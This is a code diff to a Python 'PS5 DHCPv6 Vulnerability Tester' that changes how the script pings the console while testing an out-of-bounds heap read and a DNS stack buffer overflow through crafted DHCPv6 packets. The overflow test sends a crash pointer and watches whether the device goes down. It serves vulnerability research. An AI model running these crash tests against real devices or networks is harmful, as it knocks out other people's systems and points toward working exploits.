@@ -28,7 +28,7 @@ Usage:
 
     python vuln_test.py --iface eth0 --test oob
     python vuln_test.py --iface eth0 --test overflow
-    python vuln_test.py --iface eth0 --target-ip 10.77.0.3
+    python vuln_test.py --iface eth0 --test oob
 
 Then trigger "Test Internet Connection" on the PS5.
 """
@@ -462,7 +462,7 @@ def extract_ia_addr(opts):
     return None, 0, 0
 
 
-def test_oob(sock, ifidx, target_ip):
+def test_oob(sock, ifidx):
     """Test the OOB read vulnerability."""
     print('=' * 64)
     print('  TEST 1: Out-of-Bounds Read (Heap Metadata Leak)')
@@ -610,7 +610,7 @@ def craft_overflow_advertise(txid, cid, iaid):
     return dhcp6_msg(DHCP6_ADVERTISE, txid, opts)
 
 
-def test_overflow(sock, ifidx, target_ip):
+def test_overflow(sock, ifidx):
     """Test the DNS stack overflow vulnerability."""
     print('=' * 64)
     print('  TEST 2: DNS Server Address Stack Buffer Overflow')
@@ -637,11 +637,12 @@ def test_overflow(sock, ifidx, target_ip):
         print(f'    Crash pointer: 0x4141414142424242 (MOVBE-encoded)')
         send_pkt(sock, pkt, src, ifidx)
 
+        ping_target = f'{src.split("%")[0]}%{_ifname}'
         print(f'    Monitoring system stability...')
         crashed = False
         for t in range(1, 21):
             time.sleep(1)
-            alive = ping_alive(target_ip, timeout=1)
+            alive = ping_alive(ping_target, timeout=1)
             if t % 3 == 0 or not alive:
                 status = 'ALIVE' if alive else 'DEAD'
                 print(f'    [{t:2d}s] ping={status}')
@@ -649,7 +650,7 @@ def test_overflow(sock, ifidx, target_ip):
                 crashed = True
                 print(f'    System stopped responding at ~{t}s')
                 time.sleep(2)
-                if not ping_alive(target_ip, timeout=3):
+                if not ping_alive(ping_target, timeout=3):
                     print(f'    Confirmed: system is down')
                 break
 
@@ -688,8 +689,6 @@ def main():
     parser.add_argument('--ifindex', type=int, default=None,
                         help='Interface index (Windows: from Get-NetAdapter, '
                              'bypasses name resolution)')
-    parser.add_argument('--target-ip', default='10.77.0.2',
-                        help='PS5 IPv4 address for ping checks')
     parser.add_argument('--test', choices=['oob', 'overflow', 'both'],
                         default='both',
                         help='Which test to run (default: both)')
@@ -698,7 +697,6 @@ def main():
     print()
     print('  PS5 DHCPv6 Vulnerability Tester')
     print(f'  Platform: {"Windows" if IS_WINDOWS else "Linux"}')
-    print(f'  Target: {args.target_ip}')
     print()
 
     if IS_WINDOWS:
@@ -714,15 +712,10 @@ def main():
 
     resolve_interface(args.iface, args.ifindex)
 
-    alive = ping_alive(args.target_ip)
-    if not alive:
-        print(f'  [!] Cannot ping {args.target_ip} — is the PS5 on?')
-        print(f'      Continuing anyway...\n')
-
     sock, ifidx = create_socket()
 
     if args.test in ('oob', 'both'):
-        oob_result = test_oob(sock, ifidx, args.target_ip)
+        oob_result = test_oob(sock, ifidx)
         if args.test == 'both' and oob_result:
             print('\n  OOB test done. Reboot PS5 before overflow test.')
             print('  (The overflow test will crash the network stack.)\n')
@@ -731,7 +724,7 @@ def main():
             sock, ifidx = create_socket()
 
     if args.test in ('overflow', 'both'):
-        test_overflow(sock, ifidx, args.target_ip)
+        test_overflow(sock, ifidx)
 
     sock.close()
     return 0
